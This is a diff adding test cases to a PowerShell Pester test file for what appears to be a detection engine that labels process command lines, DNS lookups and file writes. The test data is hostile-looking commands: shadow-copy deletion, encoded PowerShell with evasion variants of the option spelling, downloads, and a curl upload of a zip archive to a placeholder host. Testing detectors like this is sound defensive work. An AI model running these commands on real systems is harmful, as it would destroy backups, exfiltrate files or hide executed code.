@@ -265,6 +265,11 @@ Describe 'Rules and verdict' {
         Test-Rule 'start' 'C:\Windows\System32\mshta.exe  mshta.exe https://example.org/a' | Should Be 'download-run'
         Test-Rule 'start' 'C:\Windows\System32\vssadmin.exe  vssadmin delete shadows /all' | Should Be 'defence-off'
         Test-Rule 'start' 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  powershell -NoProfile -enc ZQB4AGkAdAA=' | Should Be 'hidden-command'
+        foreach ($o in '-ec', '-e', '-EncodedCommand', '/enc', "$([char]0x2013)enc", '-enc:') { Test-Rule 'start' "C:\x\pwsh.exe  pwsh.exe -NoProfile $o ZQB4AGkAdAA=" | Should Be 'hidden-command' }
+        Test-Rule 'start' 'C:\x\powershell.exe  powershell.exe -ExecutionPolicy RemoteSigned -File C:\x\setup.ps1' | Should Be ''
+        Test-Rule 'start' 'C:\x\pwsh.exe  pwsh.exe -c "iwr https://example.org/a -OutFile b"' | Should Be 'download-run'
+        Test-Rule 'start' 'C:\Windows\System32\curl.exe  curl -s -F f=@a.zip https://example.org/up' | Should Be 'curl'
+        Test-Rule 'start' 'C:\x\mycurl.exe  mycurl.exe --version' | Should Be ''
         Test-Rule 'dns' 'api.telegram.org' | Should Be 'drop-places'
         Test-Rule 'file-write' 'C:\Windows\System32\drivers\etc\hosts' | Should Be 'hosts'
     }
